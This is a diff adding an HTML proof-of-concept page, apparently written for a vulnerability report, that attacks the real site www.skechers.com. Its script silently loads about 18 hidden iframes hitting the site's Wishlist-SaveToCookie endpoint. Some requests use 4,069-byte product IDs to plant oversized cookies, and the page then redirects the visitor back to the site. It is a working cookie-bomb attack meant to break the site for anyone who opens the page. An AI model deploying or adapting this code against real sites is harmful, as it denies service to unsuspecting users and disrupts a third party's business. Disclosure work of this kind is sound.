@@ -1,0 +1,65 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>PoC</title>
+  <link rel="preconnect" href="https://www.skechers.com">
+</head>
+<body>
+<script>
+(function () {
+  // Many parallel first-party cookie setters on www.skechers.com.
+  // US/CA/JP Wishlist-SaveToCookie reflect a 4,069-byte pid (max browser
+  // cookie size) into wishlist_product_<site>; the other 15 storefront site
+  // IDs are served on www.skechers.com too and each sets its own ~120-180 B
+  // of unique storefront cookies (dwac_*, dwanonymous_*). All are first-party
+  // Skechers responses, so no marketing/third-party script is needed.
+  var wl = [
+    'https://www.skechers.com/on/demandware.store/Sites-USSkechers-Site/en_US/Wishlist-SaveToCookie?pid=' + 'a'.repeat(4069),
+    'https://www.skechers.com/on/demandware.store/Sites-CASkechers-Site/en_US/Wishlist-SaveToCookie?pid=' + 'b'.repeat(4069),
+    'https://www.skechers.com/on/demandware.store/Sites-JPSkechers-Site/en_US/Wishlist-SaveToCookie?pid=' + 'd'.repeat(4069),
+    'https://www.skechers.com/on/demandware.store/Sites-UKSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-DESkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-FRSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-ITSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-ESSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-NLSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-BESkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-ATSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-CHSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-PLSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-CZSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-HUSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-PTSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-IESkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-PESkechers-Site/en_US/Wishlist-SaveToCookie?pid=x'
+  ];
+
+  var loaded = 0;
+  var navigated = false;
+  function go() {
+    if (navigated) return;
+    navigated = true;
+    location.href = 'https://www.skechers.com/search/?q=shoes';
+  }
+  function done() {
+    loaded++;
+    if (loaded === wl.length) setTimeout(go, 300);
+  }
+
+  wl.forEach(function (url) {
+    var f = document.createElement('iframe');
+    f.style.display = 'none';
+    f.referrerPolicy = 'no-referrer';
+    f.onload = done;
+    f.onerror = done;
+    f.src = url;
+    document.body.appendChild(f);
+  });
+
+  // Fallback: navigate even if an iframe load event never fires.
+  setTimeout(go, 4000);
+})();
+</script>
+</body>
+</html>
